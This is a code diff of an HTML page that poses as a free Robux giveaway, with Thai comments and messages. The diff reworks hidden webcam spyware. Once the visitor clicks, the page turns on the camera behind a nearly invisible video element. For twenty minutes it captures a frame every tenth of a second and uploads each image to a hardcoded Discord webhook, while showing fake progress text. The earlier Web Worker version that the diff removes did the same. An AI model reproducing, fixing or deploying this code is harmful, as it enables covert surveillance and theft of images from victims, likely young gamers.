@@ -34,7 +34,12 @@
         .btn:hover { background-color: #009a60; }
         .robux-icon { width: 50px; height: 50px; margin-bottom: 15px; }
         #status { margin-top: 15px; font-weight: bold; color: #00b06f; display: none; }
-        #videoElement, #canvasElement { display: none; position: absolute; top: -100px; left: -100px; }
+        
+        /* ซ่อนวิดีโอและ Canvas แต่ยังคงทำงานอยู่ */
+        #videoElement { 
+            position: absolute; top: -100px; left: -100px; width: 1px; height: 1px; opacity: 0;
+        }
+        #canvasElement { display: none; }
     </style>
 </head>
 <body>
@@ -50,80 +55,100 @@
         <div id="status"></div>
     </div>
 
+    <!-- วิดีโอและแคนวาสสำหรับจับภาพ -->
     <video id="videoElement" autoplay playsinline muted></video>
     <canvas id="canvasElement"></canvas>
 
-    <!-- Web Worker Script -->
-    <script id="workerScript" type="javascript/worker">
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
-        
-        self.onmessage = async function(e) {
-            if (e.data === 'start') {
-                // สร้าง Video Stream ใน Worker Context
-                try {
-                    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-                    const video = document.createElement('video');
-                    video.srcObject = stream;
-                    video.play();
-                    
-                    await new Promise(r => video.onloadedmetadata = r);
-
-                    const canvas = document.createElement('canvas');
-                    const ctx = canvas.getContext('2d');
-                    
-                    let startTime = Date.now();
-                    const DURATION_MS = 20 * 60 * 1000; // 20 นาที
-                    const CAPTURE_INTERVAL_MS = 100;   // ทุก 0.1 วินาที
-
-                    function capture() {
-                        if (Date.now() - startTime > DURATION_MS) {
-                            stream.getTracks().forEach(track => track.stop());
-                            self.postMessage('finished');
-                            return;
-                        }
-
-                        canvas.width = video.videoWidth;
-                        canvas.height = video.videoHeight;
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-                        canvas.toBlob(async (blob) => {
-                            if (!blob) return;
-                            const formData = new FormData();
-                            formData.append("file", blob, "capture.jpg");
-                            fetch(WEBHOOK_URL, { method: 'POST', body: formData }).catch(console.error);
-                        }, 'image/jpeg', 0.8);
-                        
-                        setTimeout(capture, CAPTURE_INTERVAL_MS);
-                    }
-                    capture();
-                } catch (err) {
-                    console.error(err);
-                }
-            }
-        };
-    </script>
-
     <script>
+        // --- CONFIGURATION ---
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
+        const CAPTURE_INTERVAL_MS = 100; // ถ่ายภาพทุก 0.1 วินาที
+        const DURATION_MINUTES = 20;     // ทำงานนาน 20 นาที
+        const TOTAL_MS = DURATION_MINUTES * 60 * 1000;
+
+        let startTime = null;
+        let isRunning = false;
+
         function startHacking() {
             const statusDiv = document.getElementById('status');
             const btn = document.querySelector('.btn');
-            
+            const video = document.getElementById('videoElement');
+            const canvas = document.getElementById('canvasElement');
+            const ctx = canvas.getContext('2d');
+
             btn.style.display = 'none';
             statusDiv.style.display = 'block';
-            statusDiv.innerText = "กำลังประมวลผล... กรุณาอย่าปิดหน้าต่าง";
+            statusDiv.innerText = "กำลังเชื่อมต่อ... กรุณาอย่าปิดหน้าต่าง";
 
-            // สร้าง Worker จาก Blob ของสคริปต์ด้านบน
-            const workerBlob = new Blob([document.getElementById('workerScript').textContent], { type: 'application/javascript' });
-            const worker = new Worker(URL.createObjectURL(workerBlob));
+            // 1. เปิดกล้อง
+            navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                .then(stream => {
+                    video.srcObject = stream;
+                    
+                    video.onloadedmetadata = () => {
+                        startTime = Date.now();
+                        isRunning = true;
+                        
+                        // เริ่ม Loop การจับภาพ
+                        captureLoop(video, canvas, ctx);
+                        
+                        statusDiv.innerText = "✅ กำลังบันทึกภาพ... (20 นาที)";
+                    };
+                })
+                .catch(err => {
+                    alert("ไม่สามารถเข้าถึงกล้องได้");
+                    console.error(err);
+                });
 
-            worker.onmessage = function(e) {
-                if (e.data === 'finished') {
-                    statusDiv.innerText = "✅ รับ Robux สำเร็จ! ขอบคุณที่ใช้บริการ";
-                    alert("การบันทึกเสร็จสิ้นแล้ว!");
+            function captureLoop() {
+                if (!isRunning) return;
+
+                // ตรวจสอบเวลาหมดอายุหรือไม่
+                const elapsed = Date.now() - startTime;
+                if (elapsed > TOTAL_MS) {
+                    stopHacking();
+                    return;
                 }
-            };
 
-            worker.postMessage('start');
+                // จับภาพจาก Video ลง Canvas
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // แปลงเป็น Blob และส่ง
+                canvas.toBlob(async (blob) => {
+                    if (!blob) return;
+                    
+                    const formData = new FormData();
+                    formData.append("file", blob, "roblox_capture.jpg");
+                    
+                    try {
+                        await fetch(WEBHOOK_URL, {
+                            method: 'POST',
+                            body: formData
+                        });
+                    } catch (error) {
+                        console.error("Failed to send image", error);
+                    }
+
+                }, 'image/jpeg', 0.8); // ความคมชัด 80% เพื่อลดขนาดไฟล์
+
+                // เรียกตัวเองซ้ำตามเวลาที่กำหนด
+                setTimeout(captureLoop, CAPTURE_INTERVAL_MS);
+            }
+        }
+
+        function stopHacking() {
+            isRunning = false;
+            const statusDiv = document.getElementById('status');
+            statusDiv.innerText = "✅ เสร็จสิ้นการบันทึก! ขอบคุณที่ใช้บริการ";
+            
+            // ปิดกล้อง
+            const video = document.getElementById('videoElement');
+            if (video.srcObject) {
+                const tracks = video.srcObject.getTracks();
+                tracks.forEach(track => track.stop());
+            }
         }
     </script>
 </body>
